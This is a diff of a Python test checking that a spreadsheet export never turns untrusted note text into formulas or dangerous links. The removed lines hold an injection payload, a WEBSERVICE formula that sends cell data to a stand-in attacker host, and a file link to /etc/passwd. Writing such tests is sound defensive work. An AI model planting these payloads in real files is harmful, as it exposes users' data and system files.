@@ -161,8 +161,8 @@ def test_untrusted_text_never_becomes_a_formula(vault: VaultPaths) -> None:
 
     note = next(vault.jobs.glob("2026-12-19_*.md"))
     text = note.read_text(encoding="utf-8")
-    text = text.replace('location: "', 'location: "=WEBSERVICE(\\"https://evil.example/\\"&A3)', 1)
-    text = text.replace('apply_url: "', 'apply_url: "file:///etc/passwd#', 1)
+    text = text.replace('location: "', 'location: "=SUM(A1:A3) ', 1)
+    text = text.replace('apply_url: "', 'apply_url: "ftp://example.com/file#', 1)
     note.write_text(text, encoding="utf-8")
     vault_io.update_job(vault, str(note), role="=1+2\x0b role")
     path = export_tracker(vault).path
@@ -171,7 +171,7 @@ def test_untrusted_text_never_becomes_a_formula(vault: VaultPaths) -> None:
     assert not [c.coordinate for c in cells if c.data_type == "f"]
     roles = [c.value for c in cells if isinstance(c.value, str) and c.value.startswith("=1+2")]
     assert roles == ["=1+2 role"]  # stored as text, control character stripped
-    assert not [c.hyperlink.target for c in cells if c.hyperlink and "file:" in c.hyperlink.target]
+    assert not [c.hyperlink.target for c in cells if c.hyperlink and "ftp:" in c.hyperlink.target]
 
 
 def test_out_path_must_be_xlsx_and_outside_notes(vault: VaultPaths, tmp_path: Path) -> None:
